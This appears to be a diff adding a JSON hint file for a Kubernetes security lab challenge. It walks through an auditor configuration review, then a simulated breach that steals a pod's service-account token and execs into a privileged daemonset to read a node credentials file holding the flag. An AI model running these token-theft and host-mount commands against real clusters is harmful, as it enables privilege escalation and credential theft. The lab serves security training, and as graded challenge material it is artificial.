@@ -1,0 +1,42 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again. After the setup steps, never run an assessment command without `--kubeconfig`: plain kubectl is cluster-admin and proves nothing."
+  },
+  {
+    "title": "Phase 0–1: identities ready",
+    "cmd": "AKC=\"$PWD/.lab/acme-auditor.kubeconfig\"\nkubectl --kubeconfig \"$AKC\" auth whoami\nkubectl --kubeconfig \"$AKC\" get deploy,ds,pods,svc,serviceaccounts,roles,rolebindings,networkpolicies",
+    "explain": "Build the auditor file with lab step 3 first. If `whoami` is `Unauthorized`, the 4-hour token expired — rerun step 3. Start an evidence log now: time, identity, command, trimmed output."
+  },
+  {
+    "title": "Phase 2: configuration review as the auditor",
+    "cmd": "kubectl --kubeconfig \"$AKC\" get rolebindings -o wide\nkubectl --kubeconfig \"$AKC\" get roles -o yaml | grep -A6 'rules:'\nkubectl --kubeconfig \"$AKC\" get ns acme-payments --show-labels\nkubectl --kubeconfig \"$AKC\" get deploy,ds -o yaml | grep -nE 'serviceAccountName|automount|privileged|hostPath|path:|image:|imagePullPolicy|value:|securityContext'",
+    "explain": "Work through the lesson's questions for every workload and identity: rights, token mounting, privilege and host mounts, Pod Security labels, NetworkPolicies, image source and pinning, credentials in plain text. Write each weakness down as its own finding."
+  },
+  {
+    "title": "Phase 3: assume breach from payments-api",
+    "cmd": "kubectl -n acme-payments exec deploy/payments-api -- ls /var/run/secrets/kubernetes.io/serviceaccount/\nkubectl -n acme-payments exec deploy/payments-api -- id",
+    "explain": "If a `token` is mounted, that token is the identity an attacker gets with the RCE. Act only with it from now on (lab step 5 gives you the interactive shell)."
+  },
+  {
+    "title": "Turn the pod's token into a kubeconfig",
+    "cmd": "SKC=\"$PWD/.lab/acme-stolen.kubeconfig\"\nSERVER=$(kubectl config view --minify -o jsonpath='{.clusters[0].cluster.server}')\nkubectl config view --raw --minify -o jsonpath='{.clusters[0].cluster.certificate-authority-data}' | base64 -d > .lab/acme-ca.crt\nkubectl --kubeconfig \"$SKC\" config set-cluster acme --server=\"$SERVER\" --certificate-authority=.lab/acme-ca.crt --embed-certs\nkubectl --kubeconfig \"$SKC\" config set-credentials payments-sa --token=\"$(kubectl -n acme-payments exec deploy/payments-api -- cat /var/run/secrets/kubernetes.io/serviceaccount/token)\"\nkubectl --kubeconfig \"$SKC\" config set-context stolen --cluster=acme --user=payments-sa --namespace=acme-payments\nkubectl --kubeconfig \"$SKC\" config use-context stolen\nrm .lab/acme-ca.crt; chmod 600 \"$SKC\"\nkubectl --kubeconfig \"$SKC\" auth can-i --list | head -3",
+    "explain": "Same pattern as the auditor file, but with the token taken from the pod: everything you do with `$SKC` counts as the compromised pod. Read the `can-i --list` answer carefully; it tells you how far the token reaches."
+  },
+  {
+    "title": "Phase 4: chain to the node",
+    "cmd": "kubectl --kubeconfig \"$SKC\" get ds,pods -o wide\nkubectl --kubeconfig \"$SKC\" exec ds/node-log-shipper -- sh -c 'env | grep -i -E \"file|cred\"; ls /host/etc'",
+    "explain": "Combine what the token may do with the most privileged workload in the namespace (the review in phase 2 points to it). Its environment names a credentials file on the node, reachable through its host mount."
+  },
+  {
+    "title": "Read the end of the chain and submit",
+    "cmd": "kubectl --kubeconfig \"$SKC\" exec ds/node-log-shipper -- sh -c 'cat \"$SHIPPER_CREDENTIALS_FILE\"'",
+    "explain": "The `api_key=` line holds the CSL{...} value: submit only the CSL{...} part. Stop there: do not read `admin.conf` or other node credentials — note that they are reachable, as the rules of engagement require."
+  },
+  {
+    "title": "Phases 5–6: triage, report, clean up",
+    "cmd": "kubectl -n acme-assessment delete pod --all\nfind .lab -maxdepth 1 -name 'acme-*' -print -delete",
+    "explain": "Rate each weakness on its own, then add the attack chain section and the cheapest link to break first. This walkthrough deliberately does not list every finding: once you submit the flag, the **debrief** unlocks and serves as the answer key for your report."
+  }
+]
